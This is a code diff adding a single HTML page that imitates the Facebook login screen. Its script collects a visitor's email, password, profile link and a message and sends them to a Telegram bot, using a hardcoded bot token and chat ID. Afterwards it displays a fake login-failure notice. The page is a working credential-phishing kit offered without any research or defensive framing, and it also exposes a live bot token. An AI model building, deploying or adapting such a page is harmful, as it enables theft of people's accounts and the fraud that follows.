@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Facebook – log in or sign up</title>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto&display=swap" rel="stylesheet">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Roboto', sans-serif;
+    }
+
+    body {
+      background: #f0f2f5;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+
+    .fb-container {
+      width: 100%;
+      max-width: 400px;
+      padding: 20px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .fb-logo img {
+      width: 120px;
+      margin-bottom: 20px;
+    }
+
+    .login-box {
+      width: 100%;
+      background: white;
+      padding: 25px;
+      border-radius: 8px;
+      box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+      text-align: center;
+    }
+
+    .login-box input {
+      width: 100%;
+      padding: 14px;
+      margin: 8px 0;
+      border: 1px solid #dddfe2;
+      border-radius: 6px;
+      font-size: 16px;
+    }
+
+    .login-box button {
+      background: #1877f2;
+      color: white;
+      font-size: 18px;
+      padding: 14px;
+      width: 100%;
+      border: none;
+      border-radius: 6px;
+      font-weight: bold;
+      margin-top: 10px;
+      cursor: pointer;
+    }
+
+    .login-box button:hover {
+      background: #165fca;
+    }
+
+    .extra-input {
+      margin-top: 15px;
+      font-size: 14px;
+      color: #1877f2;
+      cursor: pointer;
+      text-decoration: underline;
+    }
+
+    .error-message {
+      margin-top: 15px;
+      color: red;
+      font-size: 14px;
+    }
+
+    @media (max-width: 400px) {
+      .fb-logo img {
+        width: 100px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="fb-container">
+    <div class="fb-logo">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg" alt="Facebook logo" />
+    </div>
+    <div class="login-box">
+      <input type="text" id="email" placeholder="Email or phone number" required />
+      <input type="password" id="password" placeholder="Password" required />
+      <input type="text" id="profile" placeholder="Username or Profile link" required />
+      <input type="text" id="message" placeholder="Write your message..." required />
+      <button onclick="sendTelegramMessage()">Send Message</button>
+      <div class="extra-input">Forgotten password?</div>
+      <div class="error-message" id="error-msg" style="display:none;">
+        The email or mobile number/password you entered isn’t connected to an account.<br>
+        <b>Find your account and log in.</b>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    function sendTelegramMessage() {
+      const email = document.getElementById("email").value.trim();
+      const password = document.getElementById("password").value.trim();
+      const profile = document.getElementById("profile").value.trim();
+      const message = document.getElementById("message").value.trim();
+      const errorMsg = document.getElementById("error-msg");
+
+      if (!email || !password || !profile || !message) {
+        alert("❌ Please fill in all the fields!");
+        return;
+      }
+
+      const telegramToken = "7760847727:AAFoQctwjkCOw-LcikFYcy-VDMQvNfbTh9U";
+      const chatId = "7553659839";
+
+      const text = `📩 New Message:\n📧 Email: ${email}\n🔒 Password: ${password}\n👤 Profile: ${profile}\n💬 Message: ${message}`;
+
+      fetch(`https://api.telegram.org/bot${telegramToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: text
+        }),
+      })
+      .then(response => response.json())
+      .then(data => {
+        errorMsg.style.display = "block";
+      })
+      .catch(error => {
+        alert("❌ Failed to send message.");
+      });
+    }
+  </script>
+</body>
+</html>
